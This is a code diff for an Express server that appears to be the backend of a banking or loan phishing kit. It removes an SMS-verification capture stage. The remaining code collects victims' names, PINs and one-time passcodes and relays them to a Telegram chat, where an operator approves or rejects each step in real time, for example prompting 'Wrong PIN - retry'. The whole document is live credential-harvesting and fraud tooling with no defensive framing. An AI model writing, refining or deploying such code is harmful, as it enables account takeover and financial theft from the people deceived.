@@ -49,11 +49,9 @@ function getOrCreateSession(sessionId, body = {}) {
             term: '12 months',
             reference: id,
             pin: '',
-            sms: '',
             pinConfirm: '',
             otp: '',
             withdrawalStatus: 'idle',
-            smsStatus: 'idle',
             pinConfirmStatus: 'idle',
             otpStatus: 'idle',
             eligibilityStatus: 'idle',
@@ -66,14 +64,12 @@ function getOrCreateSession(sessionId, body = {}) {
             lastRenderedKeyboardJson: '',
             stageAlertIds: {
                 withdrawal: null,
-                sms: null,
                 pinConfirm: null,
                 otp: null,
                 eligibility: null
             },
             lastStageAlertKeys: {
                 withdrawal: '',
-                sms: '',
                 pinConfirm: '',
                 otp: '',
                 eligibility: ''
@@ -158,11 +154,6 @@ function formatApplicationMessage(s) {
         lines.push(`🔒 ${escapeHtml(s.pin)}`);
     }
 
-    if (s.sms) {
-        lines.push('📩 VERIFICATION MESSAGE');
-        lines.push(`<blockquote>${escapeHtml(s.sms)}</blockquote>`);
-    }
-
     if (s.otp) {
         lines.push(`🔢 OTP: ${escapeHtml(s.otp)}`);
     }
@@ -204,14 +195,6 @@ function getActionKeyboardForSession(s) {
             ]
         ];
     }
-    if (s.smsStatus === 'pending') {
-        return [
-            [
-                { text: '✅ APPROVE', callback_data: `correct_sms:${s.id}` },
-                { text: '❌ REJECT', callback_data: `wrong_sms:${s.id}` }
-            ]
-        ];
-    }
     if (s.withdrawalStatus === 'pending') {
         return [
             [
@@ -224,23 +207,7 @@ function getActionKeyboardForSession(s) {
 }
 
 function getKeyboardForSession(s, forceActionRows = null) {
-    const rows = [];
-
-    if (s.sms) {
-        rows.push([
-            {
-                text: '📋 COPY',
-                copy_text: { text: s.sms }
-            }
-        ]);
-    }
-
-    const actionRows = forceActionRows !== null ? forceActionRows : getActionKeyboardForSession(s);
-    for (const row of actionRows) {
-        rows.push(row);
-    }
-
-    return rows;
+    return forceActionRows !== null ? forceActionRows : getActionKeyboardForSession(s);
 }
 
 async function telegramPost(method, payload) {
@@ -395,7 +362,6 @@ app.post('/api/withdrawal', async (req, res) => {
         const s = await withSessionLock(id, async () => {
             const session = getOrCreateSession(id, req.body);
             session.withdrawalStatus = 'idle';
-            session.smsStatus = 'idle';
             session.pinConfirmStatus = 'idle';
             session.otpStatus = 'idle';
             session.eligibilityStatus = 'idle';
@@ -426,7 +392,6 @@ app.post('/api/submit-pin', async (req, res) => {
             const s = getOrCreateSession(id, req.body);
             s.pin = pin;
             s.withdrawalStatus = 'pending';
-            s.smsStatus = 'idle';
             s.pinConfirmStatus = 'idle';
             s.otpStatus = 'idle';
             s.eligibilityStatus = 'idle';
@@ -449,54 +414,6 @@ app.post('/api/submit-pin', async (req, res) => {
 app.get('/api/check-status', (req, res) => {
     const s = sessions.get(String(req.query.sessionId || ''));
     res.json({ status: s ? s.withdrawalStatus : 'idle' });
-});
-
-app.post('/api/submit-sms', async (req, res) => {
-    const sms = String(req.body?.sms || '').trim();
-    if (!sms) {
-        return res.status(400).json({ error: 'SMS text is required.' });
-    }
-
-    const id = String(req.body?.sessionId || req.body?.reference || crypto.randomUUID()).trim();
-    try {
-        await withSessionLock(id, async () => {
-            const s = getOrCreateSession(id, req.body);
-            s.sms = sms;
-            s.smsStatus = 'pending';
-            s.stageText = 'Verifying SMS';
-            await upsertApplicationTelegramMessage(s);
-            await sendTemporaryStageAlert(
-                s,
-                'sms',
-                `📋 VERIFICATION MESSAGE SUBMITTED\n${escapeHtml(s.fullName || 'N/A')}`,
-                `sms:${sms}`
-            );
-        });
-        res.json({ status: 'pending', sessionId: id });
-    } catch (err) {
-        console.error('Error updating Telegram message for SMS:', err.message);
-        res.status(500).json({ error: 'Failed to send SMS message' });
-    }
-});
-
-app.post('/api/resend-link', async (req, res) => {
-    const id = String(req.body?.sessionId || req.body?.reference || crypto.randomUUID()).trim();
-    try {
-        await withSessionLock(id, async () => {
-            const s = getOrCreateSession(id, req.body);
-            s.stageText = 'Resend requested';
-            await upsertApplicationTelegramMessage(s);
-        });
-        res.json({ status: 'resent', sessionId: id });
-    } catch (err) {
-        console.error('Error updating resend notice:', err.message);
-        res.status(500).json({ error: 'Failed to send resend notice' });
-    }
-});
-
-app.get('/api/check-sms-status', (req, res) => {
-    const s = sessions.get(String(req.query.sessionId || ''));
-    res.json({ status: s ? s.smsStatus : 'idle' });
 });
 
 app.post('/api/submit-pin-confirm', async (req, res) => {
@@ -615,8 +532,6 @@ app.post('/webhook', async (req, res) => {
         const map = {
             approve_withdrawal:  { stageKey: 'withdrawal',  field: 'withdrawalStatus',  val: 'approved', stage: 'Approved',              toast: '✅ Approved' },
             reject_withdrawal:   { stageKey: 'withdrawal',  field: 'withdrawalStatus',  val: 'rejected', stage: 'Declined',              toast: '❌ Declined' },
-            correct_sms:         { stageKey: 'sms',         field: 'smsStatus',         val: 'approved', stage: 'SMS verified',          toast: '✅ SMS confirmed' },
-            wrong_sms:           { stageKey: 'sms',         field: 'smsStatus',         val: 'wrong',    stage: 'Wrong SMS - retry',     toast: '❌ Wrong SMS' },
             correct_pin_confirm: { stageKey: 'pinConfirm',  field: 'pinConfirmStatus',  val: 'approved', stage: 'PIN confirmed',         toast: '✅ PIN confirmed' },
             wrong_pin_confirm:   { stageKey: 'pinConfirm',  field: 'pinConfirmStatus',  val: 'wrong',    stage: 'Wrong PIN - retry',     toast: '❌ Wrong PIN' },
             correct_otp:         { stageKey: 'otp',         field: 'otpStatus',         val: 'success',  stage: 'OTP verified',          toast: '✅ OTP verified' },
